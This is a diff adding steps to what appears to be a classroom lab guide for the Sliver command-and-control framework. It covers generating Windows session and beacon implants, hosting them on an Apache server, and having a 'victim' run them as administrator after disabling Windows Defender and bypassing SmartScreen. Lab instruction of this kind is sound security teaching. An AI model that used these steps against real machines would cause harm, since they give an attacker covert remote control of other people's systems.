@@ -74,6 +74,180 @@ Now if you go to another tab and run the Sliver client, it should not be able to
 
 Note: Make sure to change the IP address to your kali machine IP address. 
 
+<img width="495" height="86" alt="image" src="https://github.com/user-attachments/assets/e9e394e3-bc76-4529-ab4b-e4ba19be443d" />
+
+Now if you go to another tab and import the Sliver client configuration as seen in figure 1.4.
+
+<img width="419" height="39" alt="image" src="https://github.com/user-attachments/assets/b488569c-0b9c-4958-9383-fccb9688950f" />
+
+Now if you run the Sliver client, it should be able to connect to the team server and we should be able to receive a welcome message too, similar to the one in figure 1.5.
+
+<img width="650" height="289" alt="image" src="https://github.com/user-attachments/assets/cfa01e1a-6477-46f9-9fee-d58d008fb0a3" />
+
+## Task #2 — Creating and Using Implants
+
+In this task we will start by creating our profiles and two different types of implants: sessions and beacons.
+
+Since we will be generating different types of implants, it is easier to create profiles and then use those profiles as a base to build implants.
+
+**2.1. Creating Session Implant**
+
+Let us first create the profile that we need, which can be seen in the command below.
+
+<img width="691" height="42" alt="image" src="https://github.com/user-attachments/assets/65ede893-8bde-4728-9fa5-8616f9a6568c" />
+
+Note: Make sure to change the IP address to your Kali machine IP address
+	Also note the number of dashes used. It is possible to make incomplete profiles that won’t be recognized in 2.2. If so restart 2.1 with different names such as windows-session2.
+
+**Breakdown of the options:**
+
+* new: to tell Sliver we want to create a new profile
+* mtls: the type of communication channel to be used
+* format: the type of implant
+* os: the targeted operating system
+* arch: the architecture used by our targeted system
+* windows-session: the name of our new profile (it could be anything of your choice)
+
+<img width="676" height="54" alt="image" src="https://github.com/user-attachments/assets/077a6e99-bdab-4e45-9876-7ff83d211d5d" />
+
+**Let’s create our beacon profile using the following:**
+
+<img width="862" height="44" alt="image" src="https://github.com/user-attachments/assets/ccfd5bf2-6b12-4067-b5da-866d0e9092e5" />
+
+**Breakdown of the new options:**
+
+* seconds: duration to connect back to the C2
+* jitter: randomize the call back to home
+* windows-beacon: the name used for this profile (it could be anything of your choice)
+
+# Deliverable 2.1# - Submit a screenshot showing the successful creation of the two profiles mentioned above. Your screenshot should show something similar to what is seen in figure 2.1 below.
+
+<img width="854" height="84" alt="image" src="https://github.com/user-attachments/assets/e21d5e15-d8ee-4182-a9e8-cc0534bdb87a" />
+
+**2.2. Generating Implants & Starting a Web Server**
+
+We can use the two commands below to generate a session and beacon implant:
+	Compiling will take a few minutes and is normal.
+
+`sliver > profiles generate --save /home/kali/Public/implant.exe windows-session`
+
+<img width="602" height="108" alt="image" src="https://github.com/user-attachments/assets/ab7556bf-ec5e-419d-9968-c38af7bb0794" />
+
+`sliver > profiles generate --save /home/kali/Public/beacon.exe windows-beacon`
+
+<img width="626" height="85" alt="image" src="https://github.com/user-attachments/assets/95b962fe-cf58-4aec-b117-05744a3a9e91" />
+
+Before we host them to be used, let us navigate to the ~/Public directory and check the type of implants we just created using the Linux “file” command:
+
+`file implant.exe beacon.exe`
+
+# Deliverable 2.2# - Submit a screenshot similar to what is seen in figure 2.5 that shows the type of implants you just created.
+
+<img width="518" height="56" alt="image" src="https://github.com/user-attachments/assets/1796cf0a-2083-4891-aa93-6846e70234cb" />
+
+**Starting a Web Server using apache**
+
+To install use the following command:
+
+`sudo apt install apache2`
+
+`To start the server:`
+
+`sudo systemctl start apache2`
+
+`You can also check the status of the web server with:`
+
+`sudo systemctl status apache2`
+
+You should now see something similar to the following.
+
+<img width="956" height="274" alt="image" src="https://github.com/user-attachments/assets/f39deaf3-1a61-4762-b543-dd0073ffd65f" />
+
+**2.3. Preparing a Directory for Our Files**
+
+Copying the Files to the Web Server Webroot
+Now that we have all the files we need, let's go ahead and copy the files to the Apache Web Server root directory. Before you copy any file and for organizational purposes only, create a directory named files and then copy the files into it. This can be done using the commands below:
+
+`sudo mkdir /var/www/html/files`
+
+Now copy the files:
+
+`sudo cp /home/kali/Public/*.exe /var/www/html/files`
+
+Let's make sure we have the proper permissions on the directory and the files:
+
+`sudo chmod -R 755 /var/www/html/files/`
+
+if you want to verify, use the command below:
+
+ls -lha /var/www/html/files/
+
+<img width="395" height="135" alt="image" src="https://github.com/user-attachments/assets/4a5c7426-5f0c-49cb-8321-ee9c866021f2" />
+
+# Task #3 — Interacting with Our Sessions
+
+In this task we will be interacting with our Sliver sessions. On the sliver client, run the sessions command to see what sessions are available.
+
+`sessions`
+
+
+**3.1. Activating mtls Listener**
+
+Before we download and run our implants, let's first activate the MTLS listener. This can be done using the mtls command. If everything is going as expected, then you should be able to see something similar to what is in figure 3.1.
+
+`mtls`
+
+<img width="374" height="162" alt="image" src="https://github.com/user-attachments/assets/20abf876-5907-40af-9961-b0843c1386a4" />
+
+**3.2. Downloading and Deploying Our Implants**
+
+Now that we have our listener and all the files we need go to the victim system we want to test, use your browser to navigate to the IP address of our Kali Linux system (e.g. http://10.2.10.181/files/) and then download the implants we created.
+
+Now on the Victim, right click on the implant.exe and make sure to run the executable as administrator. If you get the Windows protected your PC message as seen below, then click on More Info and then click the Run anyway button.
+
+**Note: make sure to disable Windows Defender.**
+
+At this point the implant should start its execution and should connect back to our C2. Go back to your Kali system and check your sessions.
+
+<img width="956" height="536" alt="image" src="https://github.com/user-attachments/assets/14615b4e-add1-411f-9018-d446ab364a2b" />
+
+Now use the “use” command to interact with a session of your choice.
+
+sliver > use <session-id>
+
+sliver > use sessions
+
+Note: this command should be used on the sliver client tab
+
+# Deliverable 3.1# - Submit proof that you have connected to the victim system, this could be by running the “ifconfig” command or anything or your choice (e.g. whoami, ls, etc).
+
+<img width="1736" height="598" alt="image" src="https://github.com/user-attachments/assets/e545b4a2-d5b6-4d7a-b6e5-637b1b12fe07" />
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
